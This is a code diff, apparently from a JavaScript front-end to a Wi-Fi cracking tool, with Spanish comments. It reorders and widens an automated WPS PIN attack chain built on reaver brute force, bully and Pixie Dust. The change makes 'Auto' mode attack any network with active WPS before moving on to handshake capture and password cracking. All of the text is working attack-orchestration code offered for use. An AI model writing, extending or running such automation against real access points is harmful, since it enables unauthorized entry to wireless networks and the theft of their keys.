@@ -2416,12 +2416,15 @@ function buildLinuxWpsAttempts(opts = {}) {
   const attempts = [];
   // Sin PIN hardcodeado: Pixie offline (opcional, sin -p), reaver en
   // brute force (sin -p) y bully online (sin -p).
-  if (pixieAuto) {
-    attempts.push({ tool: 'reaver', pin: null, pixie: true, seconds: reaverSecs, label: 'Reaver Pixie (sin PIN)' });
-  }
+  // Orden: primero reaver brute force sin PIN, luego bully online y al final
+  // Pixie offline. Así el Auto ataca de forma continua en vez de quedarse
+  // en una única fase de Pixie.
   attempts.push({ tool: 'reaver', pin: null, pixie: false, seconds: bruteSecs, label: 'Reaver brute force (sin -p)' });
   if (!shortPhase) {
     attempts.push({ tool: 'bully', pin: null, pixie: false, seconds: bullySecs, label: 'Bully online' });
+  }
+  if (pixieAuto) {
+    attempts.push({ tool: 'reaver', pin: null, pixie: true, seconds: reaverSecs, label: 'Reaver Pixie (sin PIN)' });
   }
   return { attempts, pbcFirst, pixieAuto };
 }
@@ -3688,10 +3691,10 @@ window.syncAttackModeUi = function () {
   const btn = $('simple-attack-btn');
   const label = $('simple-target-meta');
   const pinWrap = $('mx-pin-wrap');
-  // El modo WPS explícito (attack-mode) sigue ofreciendo el ataque WPS;
-  // un target con WPS conocido activo NO lo dispara (fase omitida,
-  // el flujo va directo a captura handshake).
-  const effectiveWps = (mode === 'wps');
+  const bssid = $('attack-bssid')?.value?.trim().toUpperCase() || '';
+  const net = (typeof lastNets !== 'undefined' && lastNets) ? lastNets : [];
+  const wpsKnown = net.some(n => String(n.bssid || '').toUpperCase() === bssid) && wpsIsKnownActive(bssid);
+  const effectiveWps = (mode === 'wps') || (wpsKnown && !wpsIsLocked(bssid));
   if (pinWrap) pinWrap.style.display = effectiveWps ? 'flex' : 'none';
   if (btn) {
     if (effectiveWps) {
@@ -3883,13 +3886,20 @@ window.simpleAttack = async function () {
     const pinRaw = valOrEmpty(($('mx-pin') || {}).value || '');
     if (pinRaw) log('[WPS] Se ignora el PIN de mx-pin en Auto (fase sin -p).', 'info');
 
-    // WPS: la fase WPS (runWpsSequence/reaver/bully/Pixie) se omite;
-    // el flujo va directo a captura handshake + crack (conocimiento
-    // de WPS no ataca con reaver/bully).
+    const runWpsSequence = async (shortPhase) => {
+      const { attempts, pbcFirst } = buildLinuxWpsAttempts({ shortPhase });
+      return runLinuxWpsPhase({ bssid, ssid, ch, attempts, pbcFirst });
+    };
+
+    // WPS: si la red tiene WPS activo conocido, atacar con reaver.
     const autoReaver = window._appConfig?.linux?.autoReaver !== false;
     if (autoReaver && !providedHash && !providedPcap && !window._simpleStop) {
       if (wpsIsKnownActive(bssid) && !wpsIsLocked(bssid)) {
-        log('[WPS] Red con WPS activo conocido: se salta la fase WPS/reaver/Pixie; se va directo a captura handshake.', 'info');
+        log('[WPS] Red con WPS activo conocido: atacando con reaver (fase WPS).', 'info');
+        const pre = await runWpsSequence(false);
+        if (pre.cracked) { cracked = true; return; }
+        if (window._simpleStop) return;
+        log(`[WPS] Fase WPS sin PSK tras ${pre.attempts ?? 0} intento(s); continúa captura handshake + crack.`, 'warn');
       } else {
         log('[WPS] Sin WPS activo (o no medido/bloqueado): se va directo a captura handshake.', 'info');
       }
